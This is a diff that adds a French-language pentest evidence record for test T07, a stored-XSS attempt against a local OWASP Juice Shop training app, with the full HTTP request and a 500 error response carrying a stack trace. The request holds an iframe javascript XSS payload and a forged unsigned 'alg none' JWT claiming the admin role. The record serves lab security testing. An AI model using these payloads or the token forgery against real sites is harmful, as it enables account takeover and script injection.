@@ -1,0 +1,87 @@
+=== PREUVE T07 — stockage commentaire XSS ===
+Date (UTC)   : 2026-12-02T18:43:54Z
+Cible        : http://127.0.0.1:3000
+Compte       : A
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A05:2025 Injection (XSS stocké)
+Observation  : un commentaire contenant du HTML est-il accepté et stocké ?
+Verdict      : NON CONFIRMÉ
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/api/Feedbacks/ HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+Content-Length: 91
+Content-Type: application/json
+
+{"UserId": 27, "comment": "<iframe src=\"javascript:alert(`xss`)\"></iframe>", "rating": 1}
+
+--- RÉPONSE ---
+HTTP/1.1 500 Internal Server Error
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Content-Encoding: gzip
+Date: Wed, 02 Dec 2026 18:43:54 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>Error: WHERE parameter &quot;captchaId&quot; has invalid &quot;undefined&quot; value</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+  outline: 0;
+}
+
+body {
+  padding: 80px 100px;
+  font: 13px "Helvetica Neue", "Lucida Grande", "Arial";
+  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));
+  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);
+  background-repeat: no-repeat;
+  color: #555;
+  -webkit-font-smoothing: antialiased;
+}
+h1, h2 {
+  font-size: 22px;
+  color: #343434;
+}
+h1 em, h2 em {
+  padding: 0 5px;
+  font-weight: normal;
+}
+h1 {
+  font-size: 60px;
+}
+h2 {
+  margin-top: 10px;
+}
+ul li {
+  list-style: none;
+}
+#stacktrace {
+  margin-left: 60px;
+}
+</style>
+  </head>
+  <body>
+    <div id="wrapper">
+      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>
+      <h2><em>500</em> Error: WHERE parameter &quot;captchaId&quot; has invalid &quot;undefined&quot; value</h2>
+      <ul id="stacktrace"><li> &nbsp; &nbsp;at SQLiteQueryGenerator.whereItemQuery (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-generator.js:1770:13)</li><li> &nbsp; &nbsp;at /home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-generator.js:1761:25</li><li> &nbsp; &nbsp;at Array.forEach (&lt;anonymous&gt;)</li><li> &nbsp; &nbsp;at SQLiteQueryGenerator.whereItemsQuery (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-generator.js:1759:35)</li><li> &nbsp; &nbsp;at SQLiteQueryGenerator.getWhereConditions (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-generator.js:2108:19)</li><li> &nbsp; &nbsp;at SQLiteQueryGenerator.selectQuery (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-generator.js:1015:28)</li><li> &nbsp; &nbsp;at SQLiteQueryInterface.select (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/dialects/abstract/query-interface.js:407:59)</li><li> &nbsp; &nbsp;at Captcha.findAll (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/model.js:1140:47)</li><li> &nbsp; &nbsp;at process.processTicksAndRejections (node:internal/process/task_queues:103:5)</li><li> &nbsp; &nbsp;at async Captcha.findOne (/home/user/.local/opt/juice-shop_20.5.0/node_modules/sequelize/lib/model.js:1240:12)</li><li> &nbsp; &nbsp;at async /home/user/.local/opt/juice-shop_20.5.0/build/routes/captcha.js:33:25</li></ul>
+    </div>
+  </body>
+</html>
+
